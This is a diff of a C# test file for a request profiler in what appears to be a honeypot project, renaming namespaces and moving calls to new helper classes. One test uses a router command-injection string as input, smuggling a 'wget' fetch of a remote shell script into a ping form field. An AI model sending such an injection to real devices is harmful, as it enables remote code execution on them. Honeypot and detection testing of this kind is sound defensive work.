@@ -1,6 +1,6 @@
-using Honeyslop.Worker.Llm;
+using Honeyslop.Worker.Profiling;
 
-namespace Honeyslop.Worker.Tests.Llm;
+namespace Honeyslop.Worker.Tests.Profiling;
 
 [TestClass]
 public sealed class RequestProfilerTests
@@ -180,11 +180,11 @@ public sealed class RequestProfilerTests
         bool refusable
     )
     {
-        var web = RequestProfiler.WebServer(host);
+        var web = WebServers.Of(host);
 
         Assert.AreEqual(
             new RequestProfile(kind, subject.Replace("{web}", web), server.Replace("{web}", web), refusable),
-            RequestProfiler.Profile(host, target, null)
+            ResponseServices.Profile(host, target, null)
         );
     }
 
@@ -199,18 +199,18 @@ public sealed class RequestProfilerTests
     [DataRow("/data/app.sqlite", "the file /data/app.sqlite on the website shop.test, served by {web}")]
     public void Profile_RandomOrBinaryFile_MayBeRefused(string target, string subject)
     {
-        var web = RequestProfiler.WebServer("shop.test");
+        var web = WebServers.Of("shop.test");
 
         Assert.AreEqual(
             new RequestProfile(ResponseKind.File, subject.Replace("{web}", web), web, true),
-            RequestProfiler.Profile("shop.test", target, null)
+            ResponseServices.Profile("shop.test", target, null)
         );
     }
 
     [TestMethod]
     public void Profile_CommandInTheBodyOfAKnownDevice_KeepsTheDeviceAndItsServer()
     {
-        var profile = RequestProfiler.Profile(
+        var profile = ResponseServices.Profile(
             "203.0.113.7",
             "/boaform/admin/formPing",
             "target_addr=;wget http://1.2.3.4/x.sh"
@@ -229,7 +229,7 @@ public sealed class RequestProfilerTests
     [TestMethod]
     public void Profile_EmbeddedDevice_RunsOnAnEmbeddedServer()
     {
-        var server = RequestProfiler.Profile("203.0.113.7", "/cgi-bin/status.cgi", null).Server;
+        var server = ResponseServices.Profile("203.0.113.7", "/cgi-bin/status.cgi", null).Server;
 
         Assert.DoesNotContain("Apache", server);
         Assert.DoesNotContain("IIS", server);
@@ -239,9 +239,9 @@ public sealed class RequestProfilerTests
     [TestMethod]
     public void WebServer_KeepsAHostOnOneServer_AndSpreadsHostsOverMany()
     {
-        string[] servers = [.. Enumerable.Range(0, 200).Select(x => RequestProfiler.WebServer($"site{x}.test"))];
+        string[] servers = [.. Enumerable.Range(0, 200).Select(x => WebServers.Of($"site{x}.test"))];
 
-        Assert.AreEqual(RequestProfiler.WebServer("Shop.Test"), RequestProfiler.WebServer("shop.test"));
+        Assert.AreEqual(WebServers.Of("Shop.Test"), WebServers.Of("shop.test"));
         Assert.IsGreaterThan(14, servers.Distinct().Count());
         Assert.IsLessThan(40, servers.GroupBy(x => x).Max(x => x.Count()));
     }
